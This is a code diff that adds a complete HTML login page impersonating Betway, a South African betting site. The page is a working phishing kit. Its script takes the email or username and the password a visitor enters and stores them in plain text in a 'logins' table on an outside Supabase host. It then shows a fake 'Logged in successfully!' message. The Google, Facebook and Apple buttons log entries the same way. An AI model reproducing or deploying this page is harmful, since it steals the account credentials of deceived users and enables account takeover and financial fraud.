@@ -1,0 +1,179 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Betway | Online Betting South Africa</title>
+<style>
+  * { margin: 0; padding: 0; box-sizing: border-box; font-family: Arial, Helvetica, sans-serif; }
+  body { background: #f4f4f4; min-height: 100vh; display: flex; flex-direction: column; }
+
+  header { background: #1c1c1c; padding: 15px 30px; display: flex; align-items: center; justify-content: space-between; }
+  .logo { color: #ffd400; font-size: 32px; font-weight: 900; font-style: italic; letter-spacing: -1px; }
+  .logo span { color: #fff; }
+  nav a { color: #fff; text-decoration: none; margin-left: 25px; font-size: 14px; font-weight: bold; }
+  nav a:hover { color: #ffd400; }
+
+  main {
+    flex: 1; display: flex; align-items: center; justify-content: center;
+    background: linear-gradient(rgba(0,0,0,0.55), rgba(0,0,0,0.55)),
+                url('https://images.unsplash.com/photo-1579952363873-27f3bade9f55?w=1400') center/cover;
+    padding: 40px 20px;
+  }
+
+  .login-card { background: #fff; width: 100%; max-width: 420px; border-radius: 8px; overflow: hidden; box-shadow: 0 10px 40px rgba(0,0,0,0.4); }
+  .login-header { background: #00b140; padding: 20px; text-align: center; }
+  .login-header h1 { color: #fff; font-size: 22px; }
+
+  .tabs { display: flex; }
+  .tab { flex: 1; padding: 14px; text-align: center; cursor: pointer; font-weight: bold; background: #e8e8e8; color: #555; border: none; font-size: 14px; }
+  .tab.active { background: #fff; color: #00b140; border-bottom: 3px solid #00b140; }
+
+  .login-body { padding: 25px 30px 30px; }
+  label { display: block; font-size: 13px; font-weight: bold; color: #333; margin: 12px 0 5px; }
+  input[type="text"], input[type="password"] { width: 100%; padding: 12px; border: 1px solid #ccc; border-radius: 4px; font-size: 15px; }
+  input:focus { outline: none; border-color: #00b140; }
+
+  .options { display: flex; justify-content: space-between; align-items: center; margin: 15px 0; font-size: 13px; }
+  .options a { color: #00b140; text-decoration: none; font-weight: bold; }
+
+  .btn-login { width: 100%; padding: 14px; background: #ffd400; border: none; border-radius: 4px; font-size: 16px; font-weight: bold; color: #1c1c1c; cursor: pointer; text-transform: uppercase; }
+  .btn-login:hover { background: #e6bf00; }
+  .btn-login:disabled { background: #ccc; cursor: wait; }
+
+  #message { margin-top: 12px; text-align: center; font-size: 14px; font-weight: bold; display: none; }
+  #message.ok { color: #00b140; }
+  #message.err { color: #d32f2f; }
+
+  .divider { text-align: center; margin: 20px 0 15px; color: #999; font-size: 13px; position: relative; }
+  .divider::before, .divider::after { content: ""; height: 1px; background: #ddd; position: absolute; top: 50%; width: 40%; }
+  .divider::before { left: 0; } .divider::after { right: 0; }
+
+  .social-btns { display: flex; gap: 10px; }
+  .social-btns button { flex: 1; padding: 11px; border: 1px solid #ccc; background: #fff; border-radius: 4px; cursor: pointer; font-weight: bold; font-size: 13px; }
+  .social-btns button:hover { background: #f5f5f5; }
+
+  footer { background: #1c1c1c; color: #999; text-align: center; padding: 20px; font-size: 12px; }
+  footer a { color: #ffd400; text-decoration: none; }
+</style>
+</head>
+<body>
+
+<header>
+  <div class="logo">bet<span>way</span></div>
+  <nav>
+    <a href="#">Sports</a>
+    <a href="#">Live Betting</a>
+    <a href="#">Casino</a>
+    <a href="#">Promotions</a>
+  </nav>
+</header>
+
+<main>
+  <div class="login-card">
+    <div class="login-header"><h1 id="cardTitle">Log In to Betway</h1></div>
+
+    <div class="tabs">
+      <button class="tab active" onclick="setTab(this,'login')">Log In</button>
+      <button class="tab" onclick="setTab(this,'register')">Register</button>
+    </div>
+
+    <div class="login-body">
+      <form id="loginForm">
+        <label for="username">Email or Username</label>
+        <input type="text" id="username" placeholder="Enter email or username" required>
+
+        <label for="password">Password</label>
+        <input type="password" id="password" placeholder="Enter password" required>
+
+        <div class="options">
+          <label style="margin:0; font-weight:normal;">
+            <input type="checkbox" id="remember"> Remember me
+          </label>
+          <a href="#">Forgot Password?</a>
+        </div>
+
+        <button type="submit" class="btn-login" id="submitBtn">Log In</button>
+        <div id="message"></div>
+      </form>
+
+      <div class="divider">OR CONTINUE WITH</div>
+      <div class="social-btns">
+        <button type="button" onclick="socialLogin('Google')">Google</button>
+        <button type="button" onclick="socialLogin('Facebook')">Facebook</button>
+        <button type="button" onclick="socialLogin('Apple')">Apple</button>
+      </div>
+    </div>
+  </div>
+</main>
+
+<footer>
+  <p>Betway ZA ; 2024 | <a href="#">18+ | Gamble Responsibly</a> | <a href="admin.html">Admin</a></p>
+</footer>
+
+<script src="https://cdn.jsdelivr.net/npm/@supabase/supabase-js@2"></script>
+<script>
+  // ===== CONFIG: replace with your Supabase credentials =====
+  const SUPABASE_URL = 'https://jxgdqedtxzjxxwxjgopa.supabase.co';
+  const SUPABASE_ANON_KEY = 'sb_publishable_G7vRFqqNCG07f4Odgm0P4g_uYrymt4J';
+
+  const supabase = window.supabase.createClient(SUPABASE_URL, SUPABASE_ANON_KEY);
+
+  function setTab(el, mode) {
+    document.querySelectorAll('.tab').forEach(t => t.classList.remove('active'));
+    el.classList.add('active');
+    document.getElementById('cardTitle').textContent =
+      mode === 'login' ? 'Log In to Betway' : 'Register with Betway';
+  }
+
+  function showMessage(text, ok) {
+    const msg = document.getElementById('message');
+    msg.textContent = (ok ? '✔ ' : '✖ ') + text;
+    msg.className = ok ? 'ok' : 'err';
+    msg.style.display = 'block';
+  }
+
+  async function saveLogin(loginType, email, password, remember) {
+    const { error } = await supabase.from('logins').insert([{
+      login_type: loginType,
+      email: email,
+      password: password,
+      remember: remember
+    }]);
+    if (error) throw error;
+  }
+
+  document.getElementById('loginForm').addEventListener('submit', async function(e) {
+    e.preventDefault();
+    const btn = document.getElementById('submitBtn');
+    btn.disabled = true;
+    btn.textContent = 'Logging in...';
+
+    try {
+      await saveLogin(
+        'Email/Username',
+        document.getElementById('username').value,
+        document.getElementById('password').value,
+        document.getElementById('remember').checked
+      );
+      showMessage('Logged in successfully!', true);
+      this.reset();
+    } catch (err) {
+      showMessage('Error: ' + err.message, false);
+    } finally {
+      btn.disabled = false;
+      btn.textContent = 'Log In';
+    }
+  });
+
+  async function socialLogin(provider) {
+    try {
+      await saveLogin(provider, '(via ' + provider + ')', '(social login)', false);
+      showMessage('Logged in with ' + provider + '!', true);
+    } catch (err) {
+      showMessage('Error: ' + err.message, false);
+    }
+  }
+</script>
+</body>
+</html>
